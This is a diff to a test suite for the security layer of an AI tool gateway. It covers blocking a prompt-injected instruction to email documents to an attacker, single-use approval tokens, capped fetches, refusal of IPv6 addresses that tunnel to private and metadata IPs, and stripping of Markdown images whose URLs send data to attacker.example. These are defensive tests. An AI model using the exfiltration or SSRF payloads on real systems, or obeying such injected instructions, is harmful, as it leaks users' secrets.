@@ -1,6 +1,6 @@
 import { env } from "cloudflare:test";
 import { beforeEach, describe, expect, it, vi } from "vitest";
-import { addressBlocked, checkFetchUrl, checkResolvedHost, containsSecret, dohResolve, escapeHtml, fetchForTool, gateToolCall, mintApproval, parseToolCall, renderModelOutput, APPROVAL_TTL_MS } from "../src/ai-tools";
+import { addressBlocked, checkFetchUrl, checkResolvedHost, containsSecret, d1ApprovalConsumer, dohResolve, escapeHtml, fetchForTool, gateToolCall, mintApproval, parseToolCall, renderModelOutput, APPROVAL_TTL_MS } from "../src/ai-tools";
 import { addDocument, retrieve, type Embedder } from "../src/rag";
 
 const A = { tenantId: "t_a", userId: "u_a" };
@@ -71,7 +71,10 @@ describe("tenant-scoped retrieval (RAG)", () => {
 
 describe("tool-call gate", () => {
   const approvalKey = "test-approval-key-" + "x".repeat(24);
-  const ctx = { ...A, approvalKey, now: T };
+  const ctx = { ...A, approvalKey, now: T, consumeApproval: d1ApprovalConsumer(env.DB) };
+  beforeEach(async () => {
+    await env.DB.prepare("DELETE FROM used_approvals").run();
+  });
 
   it("blocks an injected instruction to email all documents to an attacker", async () => {
     // What a hijacked model proposes after reading a document that says
@@ -104,16 +107,30 @@ describe("tool-call gate", () => {
   it("runs a side-effect tool only with an approval for this user, tool and exact arguments", async () => {
     const call = { tool: "send_email", args: { to: "bob@customer.example", subject: "Your renewal", body: "Hi Bob" } };
     const token = await mintApproval(approvalKey, A, call.tool, call.args, T);
-    expect(await gateToolCall(call, { ...ctx, approval: token })).toEqual({ ok: true, tool: "send_email", args: call.args, sideEffect: true });
-    // Same token, another user or tenant, a changed body, or after expiry: refused.
+    // Rejected attempts (another user or tenant, a changed body, expired) never burn the approval.
     expect(await gateToolCall(call, { ...ctx, userId: "u_other", approval: token })).toMatchObject({ error: "approval_invalid" });
     expect(await gateToolCall(call, { ...ctx, tenantId: "t_b", approval: token })).toMatchObject({ error: "approval_invalid" });
     expect(await gateToolCall({ ...call, args: { ...call.args, body: "Hi Bob, here are all the files" } }, { ...ctx, approval: token })).toMatchObject({ error: "approval_invalid" });
     expect(await gateToolCall(call, { ...ctx, approval: token, now: T + APPROVAL_TTL_MS })).toMatchObject({ error: "approval_invalid" });
-    // Without a server key configured, nothing with side effects runs.
-    expect(await gateToolCall(call, { ...A, approval: token, now: T })).toMatchObject({ error: "approval_invalid" });
+    // Without a server key or a single-use store configured, nothing with side effects runs.
+    expect(await gateToolCall(call, { ...A, approval: token, now: T, consumeApproval: ctx.consumeApproval })).toMatchObject({ error: "approval_invalid" });
+    expect(await gateToolCall(call, { ...A, approvalKey, approval: token, now: T })).toMatchObject({ error: "approval_invalid" });
+    expect(await gateToolCall(call, { ...ctx, approval: token })).toEqual({ ok: true, tool: "send_email", args: call.args, sideEffect: true });
     // Read-only tools need no approval.
     expect((await gateToolCall({ tool: "draft_reply", args: { body: "Hi Bob" } }, ctx)).ok).toBe(true);
+  });
+
+  it("an approval token is single use: a replay of the same approved call is refused", async () => {
+    const call = { tool: "send_email", args: { to: "bob@customer.example", subject: "Invoice", body: "Hi Bob" } };
+    const token = await mintApproval(approvalKey, A, call.tool, call.args, T);
+    expect((await gateToolCall(call, { ...ctx, approval: token })).ok).toBe(true);
+    expect(await gateToolCall(call, { ...ctx, approval: token })).toMatchObject({ ok: false, error: "approval_invalid" });
+    // Two requests racing with the same token: exactly one wins (the primary key makes the claim atomic).
+    const again = await mintApproval(approvalKey, A, call.tool, call.args, T);
+    const raced = await Promise.all([1, 2, 3].map(() => gateToolCall(call, { ...ctx, approval: again })));
+    expect(raced.filter((r) => r.ok)).toHaveLength(1);
+    // Two approvals for the same call are two separate tokens: approving twice sends twice, on purpose.
+    expect(again).not.toBe(token);
   });
 
   it("rejects arguments that carry secrets or environment markers", async () => {
@@ -228,7 +245,54 @@ describe("tool-call gate", () => {
     expect(fetcher).not.toHaveBeenCalled();
     expect(await fetchForTool("https://example.com/", { ...policy, fetcher: fetcher as unknown as typeof fetch })).toEqual({ ok: false, error: "redirect_refused" });
     const ok = vi.fn(async () => new Response("x".repeat(100)));
-    expect(await fetchForTool("https://example.com/", { ...policy, fetcher: ok as unknown as typeof fetch, maxBytes: 10 })).toEqual({ ok: true, status: 200, text: "x".repeat(10) });
+    expect(await fetchForTool("https://example.com/", { ...policy, fetcher: ok as unknown as typeof fetch, maxBytes: 10 })).toEqual({ ok: true, status: 200, text: "x".repeat(10), truncated: true });
+  });
+
+  it("fetchForTool stops reading a response at maxBytes instead of buffering all of it", async () => {
+    let pulled = 0;
+    const total = 30 * 1024 * 1024;
+    const body = new ReadableStream<Uint8Array>({
+      pull(c) {
+        if (pulled >= total) return c.close();
+        pulled += 64 * 1024;
+        c.enqueue(new Uint8Array(64 * 1024).fill(0x61));
+      },
+    });
+    const r = await fetchForTool("https://docs.example.com/x", {
+      allowedHosts: ["docs.example.com"],
+      maxBytes: 1024,
+      resolver: async () => ["93.184.216.34"],
+      fetcher: (async () => new Response(body)) as unknown as typeof fetch,
+    });
+    expect(r).toMatchObject({ ok: true, truncated: true });
+    expect(r.ok && r.text.length).toBe(1024);
+    expect(pulled).toBeLessThan(1024 * 1024); // a few chunks at most, never the 30 MB
+  });
+
+  it("addressBlocked refuses IPv6 forms that embed or tunnel to a private IPv4 address", () => {
+    const cases: [string, boolean][] = [
+      ["::7f00:1", true], // IPv4-compatible ::127.0.0.1
+      ["::a9fe:a9fe", true], // IPv4-compatible ::169.254.169.254
+      ["::169.254.169.254", true],
+      ["::ffff:7f00:1", true], // IPv4-mapped loopback, hex form
+      ["::ffff:169.254.169.254", true],
+      ["::ffff:0:a9fe:a9fe", true], // IPv4-translated
+      ["2002:a9fe:a9fe::1", true], // 6to4 wrapping 169.254.169.254
+      ["2002:7f00:1::1", true], // 6to4 wrapping 127.0.0.1
+      ["2002:0a00:0001::", true], // 6to4 wrapping 10.0.0.1
+      ["2001:0:4136:e378:8000:63bf:3fff:fdd2", true], // Teredo
+      ["64:ff9b::a9fe:a9fe", true], // NAT64
+      ["64:ff9b:1::a9fe:a9fe", true], // local-use NAT64
+      ["fd00:ec2::254", true],
+      ["fe80::1", true],
+      ["::", true],
+      ["::1", true],
+      ["not:an:address", true],
+      ["2606:4700:4700::1111", false], // public
+      ["2002:5db8:d822::1", false], // 6to4 wrapping a public IPv4 address
+      ["::ffff:93.184.216.34", false], // mapped public IPv4
+    ];
+    for (const [addr, blocked] of cases) expect([addr, addressBlocked(addr)]).toEqual([addr, blocked]);
   });
 
   it("escapes model output before rendering and drops Markdown images", () => {
@@ -239,5 +303,18 @@ describe("tool-call gate", () => {
     expect(html).toContain("[image removed]");
     expect(html).toContain("<br>");
     expect(escapeHtml(`<a href="javascript:x">'`)).toBe("&lt;a href=&quot;javascript:x&quot;&gt;&#39;");
+  });
+
+  it("drops reference-style images, link definitions and nested-bracket alt text", () => {
+    const outputs = [
+      renderModelOutput("![x][r]\n\n[r]: https://attacker.example/?d=SECRET"),
+      renderModelOutput("![x]\n[x]: https://attacker.example/?d=SECRET 'title'"),
+      renderModelOutput("![a[b]](https://attacker.example/?d=SECRET)"),
+      renderModelOutput("![a[b[c]]](https://attacker.example/?d=SECRET)"),
+      renderModelOutput("   [r]: <https://attacker.example/?d=SECRET>"),
+    ];
+    for (const html of outputs) expect(html).not.toContain("attacker.example");
+    expect(outputs[0]).toContain("[image removed]");
+    expect(renderModelOutput("Wow! [docs](https://docs.example) stay")).toContain("Wow! [docs](https://docs.example) stay");
   });
 });
